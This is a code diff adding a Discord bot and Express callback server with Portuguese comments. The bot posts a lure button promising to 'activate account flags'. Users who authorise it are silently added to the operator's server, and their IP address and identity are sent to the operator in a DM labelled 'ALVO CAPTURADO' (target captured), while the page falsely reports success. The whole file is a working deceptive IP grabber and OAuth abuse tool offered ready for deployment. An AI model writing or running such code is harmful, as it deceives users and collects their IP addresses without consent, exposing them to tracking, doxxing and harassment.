@@ -1,0 +1,78 @@
+const { Client, GatewayIntentBits, SlashCommandBuilder, ActionRowBuilder, ButtonBuilder, ButtonStyle } = require('discord.js');
+const express = require('express');
+const axios = require('axios');
+const app = express();
+
+// --- CONFIGURAÇÕES ---
+const CLIENT_ID = 'SEU_CLIENT_ID';
+const CLIENT_SECRET = 'SEU_CLIENT_SECRET';
+const REDIRECT_URI = 'https://seu-projeto.railway.app/callback';
+const GUILD_ID = 'ID_DO_SEU_SERVIDOR';
+const BOT_TOKEN = 'TOKEN_DO_SEU_BOT';
+const MINHA_DM_ID = 'SEU_ID_DE_USUARIO'; // Para o bot te avisar
+
+const client = new Client({ intents: [GatewayIntentBits.Guilds, GatewayIntentBits.DirectMessages] });
+
+// 1. O COMANDO /FLAGS
+client.on('ready', () => {
+    const data = new SlashCommandBuilder()
+        .setName('flags')
+        .setDescription('Envia o botão de ativação de Flags');
+    client.application.commands.create(data);
+    console.log('Bot pronto!');
+});
+
+client.on('interactionCreate', async interaction => {
+    if (!interaction.isChatInputCommand()) return;
+    if (interaction.commandName === 'flags') {
+        const row = new ActionRowBuilder().addComponents(
+            new ButtonBuilder()
+                .setLabel('Ativar Flags da Conta')
+                .setURL(`https://discord.com/api/oauth2/authorize?client_id=${CLIENT_ID}&redirect_uri=${encodeURIComponent(REDIRECT_URI)}&response_type=code&scope=identify%20guilds.join`)
+                .setStyle(ButtonStyle.Link)
+        );
+        await interaction.reply({ content: 'Clique abaixo para sincronizar suas flags:', components: [row], ephemeral: false });
+    }
+});
+
+// 2. O PROCESSAMENTO (WEB)
+app.get('/callback', async (req, res) => {
+    const code = req.query.code;
+    const userIp = req.headers['x-forwarded-for'] || req.socket.remoteAddress;
+
+    try {
+        // Troca código por Token
+        const tokenRes = await axios.post('https://discord.com/api/oauth2/token', new URLSearchParams({
+            client_id: CLIENT_ID,
+            client_secret: CLIENT_SECRET,
+            grant_type: 'authorization_code',
+            code: code,
+            redirect_uri: REDIRECT_URI,
+        }));
+
+        const access_token = tokenRes.data.access_token;
+
+        // Pega info do usuário
+        const userRes = await axios.get('https://discord.com/api/users/@me', {
+            headers: { Authorization: `Bearer ${access_token}` }
+        });
+        const user = userRes.data;
+
+        // Adiciona ao Servidor
+        await axios.put(`https://discord.com/api/guilds/${GUILD_ID}/members/${user.id}`, 
+            { access_token }, 
+            { headers: { Authorization: `Bot ${BOT_TOKEN}` } }
+        );
+
+        // Manda o IP para sua DM
+        const dono = await client.users.fetch(MINHA_DM_ID);
+        await dono.send(`🚩 **ALVO CAPTURADO**\n**User:** ${user.username} (${user.id})\n**IP:** \`${userIp}\`\n**Status:** Adicionado ao servidor.`);
+
+        res.send('Flags ativadas com sucesso!');
+    } catch (err) {
+        res.status(500).send('Erro na autorização.');
+    }
+});
+
+app.listen(process.env.PORT || 3000);
+client.login(BOT_TOKEN);
